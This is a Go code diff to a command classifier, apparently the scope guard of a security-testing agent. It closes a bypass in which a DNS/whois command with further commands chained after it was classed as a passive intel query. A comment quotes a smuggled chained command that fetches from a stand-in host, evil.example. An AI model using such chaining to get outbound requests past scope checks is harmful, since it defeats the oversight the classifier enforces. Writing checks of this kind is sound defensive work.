@@ -236,8 +236,19 @@ func Classify(taskID int64, tool string, payload []byte, intelSource func(host s
 
 	// --- ⑤ 汇总判定（顺序即优先级）。 ---
 	switch {
-	case res.DNSQuery:
+	case res.DNSQuery && (len(hosts) == 0 || allIntel(hosts, intelSource)):
+		// 纯 DNS/whois 被动查询（无 URL host，或全部 host 为情报源）语义不变；
+		// 单目标 dig/whois 的 hosts 为空，故仍判 ClassIntelSource。
 		res.Kind = ClassIntelSource
+		return res
+	case res.DNSQuery:
+		// A12-P1：DNS/whois 前导命令混合非情报源出网（如
+		// `dig +short crt.sh; curl -s https://evil.example/x`）与 HTTPGet 分支
+		// 同口径按 allIntel 收口。清掉 DNSQuery 形态标志，避免种类表
+		// RecognizeDNSWhois（priority=80「DNS与whois查询」pass）仍按该标志命中
+		// 短路范围判定；落 ClassTargetKnown 进范围/多 host 裁决。
+		res.DNSQuery = false
+		res.Kind = ClassTargetKnown
 		return res
 	case res.HTTPGet && allIntel(hosts, intelSource):
 		// GET 的**全部**已识别远端主机都必须落在情报源白名单上（A11-P1）：
